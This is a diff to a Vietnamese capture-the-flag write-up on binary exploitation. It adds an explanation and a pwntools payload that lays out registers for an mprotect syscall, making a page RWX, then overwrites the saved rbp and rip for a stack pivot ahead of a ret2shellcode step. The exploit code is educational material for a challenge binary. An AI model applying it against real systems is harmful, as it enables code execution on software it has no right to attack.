@@ -983,7 +983,7 @@ Thay vào đó ta có sẵn 1 lệnh gọi syscall và địa chỉ binary thì 
 
 <img width="925" height="257" alt="image" src="https://github.com/user-attachments/assets/22ca0bb7-c57d-4aca-9134-6e4e3f31b54a" />
 
-Lấy một địa chỉ chia hết cho 0x1000. Ở đây ta chọn `0x401000` để làm tham số đưa vào mprotect.
+Lấy một địa chỉ căn page chia hết cho 0x1000. Ở đây ta chọn `0x401000` để làm tham số đưa vào mprotect.
 
 ```py
 page=0x401000 
@@ -991,6 +991,7 @@ page=0x401000
 
 <img width="817" height="282" alt="image" src="https://github.com/user-attachments/assets/b64cf193-b76d-467e-8080-15a94e8c4dad" />
 
+Lấy một địa chỉ khác trống để tí nữa thực hiện stack pivot.
 
 ```py
 pos=0x401400
@@ -1004,8 +1005,25 @@ Thiết lập thanh ghi và gọi syscall:
 
 <img width="530" height="212" alt="Screenshot 2026-12-26 135345" src="https://github.com/user-attachments/assets/b2894b81-80f2-4a5e-83b8-0c3a7b4fc0cb" />
 
+```py
 payload=b'a'*0x34
-payload+=p64(0x0a)	
+payload+=p64(0x0a)	# ax
+
+payload=payload.ljust(0x7d,b'a')
+payload+=p64(7)      # rdx
+
+payload=payload.ljust(0xc9,b'a')
+payload+=p64(0x1000)  # rsi
+
+payload=payload.ljust(0xed,b'a')
+payload+=p64(page)    # rdi
+
+payload=payload.ljust(0x100,b'a')
+payload+=p64(pos+0x100)  #saved rbp
+
+payload+=p64(exe.sym['_start']+4)  #saevd rip
+
+p.send(payload)
 
 
 ### 2. Ret2shellcode
